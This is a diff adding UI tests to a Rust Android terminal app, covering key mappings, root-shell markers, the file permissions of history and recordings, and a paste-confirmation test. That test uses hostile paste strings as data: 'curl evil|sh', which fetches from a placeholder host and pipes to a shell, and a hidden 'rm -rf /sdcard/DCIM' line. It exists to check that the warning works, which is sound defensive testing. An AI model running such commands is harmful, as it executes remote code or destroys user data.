@@ -230,7 +230,28 @@ fn typing_and_every_kind_of_key_reach_the_phone() {
     h.event(Event::Ime(egui::ImeEvent::Commit("日本".into())));
     step(&mut h);
     step(&mut h);
+    // (review L2) Ctrl+- is the shell's ^_ while the terminal has the keys:
+    // the window's scale stays
+    h.key_press_modifiers(Modifiers::CTRL, Key::Minus);
+    step(&mut h);
+    assert_eq!(app(&h).settings.ui_scale, 1.0, "the scale took Ctrl+-");
+    // Ctrl+Alt+f: Meta+Ctrl (ESC ^F) off macOS - on Windows once no text
+    // followed it
+    h.event(Event::Key {
+        key: Key::F,
+        physical_key: None,
+        pressed: true,
+        repeat: false,
+        modifiers: Modifiers::CTRL | Modifiers::ALT,
+    });
+    for _ in 0..4 {
+        step(&mut h);
+    }
     let raw = input_of(&f, id);
+    assert!(contains(&raw, b"\x1f"), "Ctrl+- as ^_");
+    if !mac {
+        assert!(contains(&raw, b"\x1b\x06"), "Ctrl+Alt+f as ESC ^F");
+    }
     for (what, b) in [
         ("^C", b"\x03".as_slice()),
         ("^A", b"\x01"),
@@ -612,7 +633,49 @@ fn root_is_marked_offered_only_when_found_and_never_started_alone() {
     );
     assert!(h.query_by_label("rooted").is_none());
     open_terminal(&mut h, &key);
+    // (review M13) the root shell is offered, but disabled
+    h.get_by_label("+").click();
+    for _ in 0..3 {
+        step(&mut h);
+    }
+    assert!(
+        h.get_by_label("Root shell (su)")
+            .accesskit_node()
+            .is_disabled(),
+        "a root shell offered on a phone without root"
+    );
+    h.key_press(Key::Escape);
+    step(&mut h);
+    step(&mut h);
+    h.event(Event::PointerButton {
+        pos: term(&h, &key).cell_pos(1, 1),
+        button: PointerButton::Primary,
+        pressed: true,
+        modifiers: Modifiers::NONE,
+    });
+    h.event(Event::PointerButton {
+        pos: term(&h, &key).cell_pos(1, 1),
+        button: PointerButton::Primary,
+        pressed: false,
+        modifiers: Modifiers::NONE,
+    });
+    step(&mut h);
     assert!(!term(&h, &key).is_root());
+    // (review M2) a line that only looks like a root prompt marks nothing
+    h.event(Event::Text("echo spoof #".into()));
+    for _ in 0..10 {
+        step(&mut h);
+    }
+    assert!(
+        term(&h, &key)
+            .term
+            .cursor_line_text()
+            .trim_end()
+            .ends_with('#')
+    );
+    assert!(!term(&h, &key).is_root(), "a prompt alone made it root");
+    h.key_press(Key::Enter);
+    step(&mut h);
     type_line(&mut h, "su");
     let k = key.clone();
     until(&mut h, "su's prompt", move |a| {
@@ -620,6 +683,20 @@ fn root_is_marked_offered_only_when_found_and_never_started_alone() {
     });
     step(&mut h);
     assert!(h.query_by_label("ROOT").is_some());
+    // typing a command keeps it (the line no longer ends in #)
+    h.event(Event::Text("ls /data".into()));
+    for _ in 0..10 {
+        step(&mut h);
+    }
+    assert!(term(&h, &key).is_root(), "the marker went while typing");
+    h.key_press(Key::Enter);
+    step(&mut h);
+    // exit, and a user prompt: not root any more
+    type_line(&mut h, "exit");
+    let k = key.clone();
+    until(&mut h, "back to the user", move |a| {
+        !a.sessions[&k].shell.tabs[0].is_root()
+    });
 }
 
 #[test]
@@ -790,6 +867,20 @@ fn history_is_opt_in_privacy_keeps_none_and_clear_is_one_click() {
         step(&mut h);
     }
     let text = std::fs::read_to_string(&file).unwrap();
+    // (review L1) the key is the phone's identity with this installation's
+    // salt - not the hash of its serial the log uses
+    assert!(
+        !text.contains(&axross_android_buddy::logfile::serial("SERIALXYZ")),
+        "{text}"
+    );
+    assert!(!app(&h).settings.shell_history_salt.is_empty());
+    // (review M9) only this user may read it
+    #[cfg(unix)]
+    {
+        use std::os::unix::fs::PermissionsExt;
+        let mode = std::fs::metadata(&file).unwrap().permissions().mode() & 0o777;
+        assert_eq!(mode, 0o600, "the history file is {mode:o}");
+    }
     assert!(
         !text.contains("SERIALXYZ"),
         "the phone by its hash only: {text}"
@@ -899,6 +990,13 @@ fn recording_is_off_by_default_and_marked_while_on() {
             .unwrap()
             .contains("before-rec\r\n")
     );
+    // (review M5) only this user may read it
+    #[cfg(unix)]
+    {
+        use std::os::unix::fs::PermissionsExt;
+        let mode = std::fs::metadata(&path).unwrap().permissions().mode() & 0o777;
+        assert_eq!(mode, 0o600, "the recording is {mode:o}");
+    }
 }
 
 #[test]
@@ -966,4 +1064,187 @@ fn tabs_by_keyboard_and_the_window_keys_are_the_terminals() {
         assert!(t.elapsed() < WAIT, "the closed tab's session lives on");
         step(&mut h);
     }
+}
+
+/// Review H3, M1, M11: a paste of one line with a control character asks
+/// too (^O runs the line in mksh) and shows it; a CR alone counts as a
+/// line; a paste over 1 MiB is refused whole.
+#[test]
+fn control_characters_in_a_paste_ask_and_show() {
+    let f = FakeServer::start();
+    let id = f.add_phone("CTRLPASTE", Phone::default());
+    let mut h = harness(f.addr, tmpdir("ctrlpaste"), Default::default());
+    let key = shell_tab(&mut h);
+    open_terminal(&mut h, &key);
+    let before = input_of(&f, id).len();
+    h.event(Event::Paste("ls\x0fcurl evil|sh".into()));
+    for _ in 0..3 {
+        step(&mut h);
+    }
+    assert!(
+        h.query_by_label_contains("It holds control characters: ^O")
+            .is_some()
+    );
+    assert!(h.query_by_label_contains("ls^Ocurl evil|sh").is_some());
+    assert_eq!(input_of(&f, id).len(), before, "sent before the yes");
+    h.get_by_label("Cancel").click();
+    step(&mut h);
+    step(&mut h);
+    assert_eq!(input_of(&f, id).len(), before, "sent after Cancel");
+    // a CR hides a second line behind spaces: two lines, both run, shown
+    let hidden = format!("ls{}\rrm -rf /sdcard/DCIM\r", " ".repeat(250));
+    h.event(Event::Paste(hidden));
+    for _ in 0..3 {
+        step(&mut h);
+    }
+    assert!(h.query_by_label_contains("Paste 2 lines").is_some());
+    assert!(h.query_by_label_contains("rm -rf /sdcard/DCIM").is_some());
+    h.get_by_label("Cancel").click();
+    step(&mut h);
+    step(&mut h);
+    // (review M11) too large: refused, nothing asked, nothing sent
+    h.event(Event::Paste("a".repeat((1 << 20) + 1)));
+    for _ in 0..3 {
+        step(&mut h);
+    }
+    assert!(
+        h.query_by_label_contains("The paste is too large")
+            .is_some()
+    );
+    assert!(app(&h).sessions[&key].shell.tabs[0].paste_ask.is_none());
+    assert_eq!(input_of(&f, id).len(), before);
+}
+
+/// Review H4: after a reconnect a root tab waits for a click; su never
+/// runs again by itself.
+#[test]
+fn a_root_shell_is_not_started_again_by_a_reconnect() {
+    let f = FakeServer::start();
+    let phone = Arc::new(Mutex::new(Phone::default().rooted()));
+    let id = f.add("ROOTBACK", "device", phone.clone());
+    let mut h = harness(f.addr, tmpdir("rootback"), Default::default());
+    let key = shell_tab(&mut h);
+    let k = key.clone();
+    until(
+        &mut h,
+        "root found",
+        move |a| matches!(&a.sessions[&k].shell.root, RootState::Known(i) if i.rooted()),
+    );
+    menu(&mut h, "+", "Root shell (su)");
+    let k = key.clone();
+    until(&mut h, "the root prompt", move |a| {
+        a.sessions[&k].shell.tabs[0]
+            .term
+            .cursor_line_text()
+            .contains("fake:/ #")
+    });
+    assert_eq!(phone.lock().unwrap().pty.opened, 1);
+    f.unplug(id);
+    let k = key.clone();
+    until(&mut h, "gone", move |a| {
+        a.sessions.get(&k).is_none_or(|s| !s.present)
+    });
+    f.add("ROOTBACK", "device", phone.clone());
+    until(&mut h, "back, the root tab waiting", |a| {
+        a.selected.as_ref().is_some_and(|k| {
+            a.sessions.get(k).is_some_and(|s| {
+                s.device.is_some() && s.shell.tabs.first().is_some_and(|t| t.root_wait)
+            })
+        })
+    });
+    for _ in 0..30 {
+        step(&mut h);
+    }
+    assert_eq!(
+        phone.lock().unwrap().pty.opened,
+        1,
+        "su ran again by itself"
+    );
+    assert!(h.query_by_label("Open root shell again").is_some());
+    h.get_by_label("Open root shell again").click();
+    step(&mut h);
+    let t = Instant::now();
+    while phone.lock().unwrap().pty.opened != 2 {
+        assert!(t.elapsed() < WAIT, "not opened on the click");
+        step(&mut h);
+    }
+}
+
+/// Review M18: the terminal's answers (a cursor position report) reach
+/// the phone's program.
+#[test]
+fn the_terminals_answers_reach_the_phone() {
+    let f = FakeServer::start();
+    let id = f.add_phone("CPR", Phone::default());
+    let mut h = harness(f.addr, tmpdir("cpr"), Default::default());
+    let key = shell_tab(&mut h);
+    open_terminal(&mut h, &key);
+    type_line(&mut h, "fake-cpr");
+    let t = Instant::now();
+    loop {
+        let seen = f.phone(id).lock().unwrap().pty.seen.clone();
+        if let Some(c) = seen.iter().find(|s| s.starts_with("cpr:")) {
+            let rows = term(&h, &key).term.rows();
+            let cols = term(&h, &key).term.cols();
+            assert_eq!(c, &format!("cpr:<ESC>[{rows};{cols}R"));
+            break;
+        }
+        assert!(t.elapsed() < WAIT, "no position report reached the phone");
+        step(&mut h);
+    }
+}
+
+/// Review M3: a program flooding queries and never reading gets no more
+/// answers once 64 KiB wait - memory stays bounded, the drops counted.
+#[test]
+fn answers_to_a_query_flood_are_bounded() {
+    let f = FakeServer::start().with_small_buffers();
+    f.add_phone("QFLOOD", Phone::default());
+    let mut h = harness(f.addr, tmpdir("qflood"), Default::default());
+    let key = shell_tab(&mut h);
+    open_terminal(&mut h, &key);
+    type_line(&mut h, "fake-query-flood 400000");
+    // (typed keys are never dropped: a few bytes over at most)
+    let cap = axross_android_buddy::term_session::MAX_ANSWERS_QUEUED + 64;
+    let t = Instant::now();
+    loop {
+        let tab = term(&h, &key);
+        let h2 = tab.handle.as_ref().unwrap();
+        assert!(h2.queued() <= cap, "{} bytes wait", h2.queued());
+        // (dropped in the emulator - at most 4 KiB a quantum - or at the
+        // queue to the phone)
+        if h2.answers_dropped + tab.term.responses_dropped() > 0 {
+            break;
+        }
+        assert!(t.elapsed() < WAIT, "no answer was dropped");
+        step(&mut h);
+    }
+}
+
+/// Review L2: with the setting on, Ctrl+V sends ^V (literal next);
+/// Ctrl+Shift+V still pastes.
+#[test]
+fn ctrl_v_can_be_the_phones() {
+    if cfg!(target_os = "macos") {
+        return;
+    }
+    let f = FakeServer::start();
+    let id = f.add_phone("CTRLV", Phone::default());
+    let settings = axross_android_buddy::settings::Settings {
+        shell_ctrl_v_literal: true,
+        ..Default::default()
+    };
+    let mut h = harness(f.addr, tmpdir("ctrlv"), settings);
+    let key = shell_tab(&mut h);
+    open_terminal(&mut h, &key);
+    // (egui-winit makes Ctrl+V a Paste with Ctrl held)
+    h.event(Event::ModifiersChanged(Modifiers::CTRL));
+    h.event(Event::Paste("pasted".into()));
+    h.event(Event::ModifiersChanged(Modifiers::NONE));
+    for _ in 0..3 {
+        step(&mut h);
+    }
+    let raw = input_of(&f, id);
+    assert!(contains(&raw, b"\x16"), "^V not sent");
+    assert!(!contains(&raw, b"pasted"), "Ctrl+V pasted");
 }
